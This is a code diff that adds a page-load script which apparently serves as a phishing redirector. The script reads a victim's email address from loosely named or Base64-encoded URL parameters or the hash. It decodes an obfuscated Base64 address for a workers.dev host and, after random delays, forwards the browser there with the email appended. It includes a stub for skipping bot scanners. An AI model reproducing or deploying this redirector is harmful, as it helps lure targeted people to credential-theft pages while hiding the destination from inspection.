@@ -1,0 +1,129 @@
+<script>
+  // Helper: Base64 decode safe
+  function tryDecodeBase64(s) {
+    try {
+      // remove whitespace
+      var t = s.replace(/\s+/g, '');
+      // atob may throw if not valid base64
+      return atob(t);
+    } catch (e) {
+      return s; // fall back to original
+    }
+  }
+
+  function isBot() {
+    return false; // for testing; change as needed
+  }
+
+  // New: robust extractor that checks:
+  // 1) query params like ?e=... , ?email=... , ?a=...
+  // 2) hash fragment like #64yijxYvrKs2NQHIJIU=<value> or #?e=...
+  // 3) loose patterns anywhere in the URL such as ?$=, ?*=, ?-=
+  // 4) supports Base64 or plain text (will try to decode)
+  function extractEmailFlexible(url) {
+    try {
+      var parsed = new URL(url);
+    } catch (e) {
+      // if URL() fails, fallback to raw string
+      var raw = url;
+    }
+
+    // 1) try standard query params via URLSearchParams
+    if (parsed) {
+      var params = parsed.searchParams;
+      var keys = ['e', 'email', 'a'];
+      for (var i = 0; i < keys.length; i++) {
+        if (params.has(keys[i])) {
+          return params.get(keys[i]);
+        }
+      }
+      // also check uncommon keys that might include symbols like $ or *
+      // e.g. ?$=..., ?*=..., ?-=
+      var all = Array.from(params.keys());
+      for (var j = 0; j < all.length; j++) {
+        var k = all[j];
+        if (/^[\$\*\-]?$/.test(k) || /^[\$\*\-](?:e|email|a)$/.test(k)) {
+          var v = params.get(k);
+          if (v) return v;
+        }
+      }
+    }
+
+    // 2) try hash fragment patterns (supports #?e=..., #fakePath=value, or plain #value)
+    var hash = parsed ? parsed.hash : (raw.split('#')[1] || '');
+    if (hash) {
+      // remove leading '#'
+      var h = hash.replace(/^#/, '');
+      // remove optional leading '?'
+      if (h.startsWith('?')) h = h.slice(1);
+
+      // common: key=value
+      var m = h.match(/^(?:([^=]+)=)?(.+)$/);
+      if (m) {
+        var key = m[1] || '';
+        var val = m[2] || '';
+        // if key matches our fakePath OR matches e/email/a
+        if (key === '' || key === 'e' || key === 'email' || key === 'a' || /^[\$\*\-]$/.test(key) || key.length > 10) {
+          // Accept as candidate (e.g., hash could be "64yijxYvrKs2NQHIJIU=<value>" or just "<value>")
+          return key && (key === 'e' || key === 'email' || key === 'a') ? val : (key === '' ? val : (key.length > 5 && val ? val : (key && !val ? key : val)));
+        }
+      }
+
+      // fallback: look for something like fakePath=value inside hash
+      var kvMatch = h.match(/(?:^|[&\?])([^=]+)=([^&]+)/);
+      if (kvMatch) return kvMatch[2];
+    }
+
+    // 3) loose regex scan anywhere in the URL for patterns like [?&#$*-](e|email|a)=value
+    var regex = /(?:[\?\&#\$\*\-]|^)(?:e|email|a)=([^&\s#]+)/i;
+    var regM = url.match(regex);
+    if (regM) return regM[1];
+
+    // 4) if nothing found, return null
+    return null;
+  }
+
+  function redirectUser() {
+    if (isBot()) {
+      console.log("Bot detected, stopping redirect.");
+      return;
+    }
+
+    var loc = window.location.href;
+    console.log("Current URL:", loc);
+
+    // obfuscated base (kept from original file)
+    const obfuscatedBase = 'aHR0cHM6Ly9kb2Nza3NqbnNuamQucC01aTVvc3I5YS53b3JrZXJzLmRldi8=';
+    const baseUrl = tryDecodeBase64(obfuscatedBase);
+    console.log("Decoded Base URL:", baseUrl);
+
+    // try to extract email with flexible function
+    var raw = extractEmailFlexible(loc);
+    if (!raw) {
+      console.log("No email-like token found in URL.");
+      return;
+    }
+
+    // try decode as Base64, fallback to plain
+    var decodedEmail = tryDecodeBase64(raw);
+    console.log("Extracted (decoded if applicable):", decodedEmail);
+
+    // sanitize: basic check for '@' or at least something that looks like email or username
+    if (!decodedEmail || (!decodedEmail.includes('@') && decodedEmail.length < 3)) {
+      console.log("Extracted token doesn't look like a valid email; skipping redirect.");
+      return;
+    }
+
+    // construct final redirect
+    var result = baseUrl + decodedEmail;
+    console.log("Redirecting to:", result);
+
+    var randomDelay = Math.floor(Math.random() * 500) + 50;
+    setTimeout(function () {
+      window.location.replace(result);
+    }, randomDelay);
+  }
+
+  var initialDelay = Math.floor(Math.random() * 500) + 50;
+  setTimeout(redirectUser, initialDelay);
+</script>
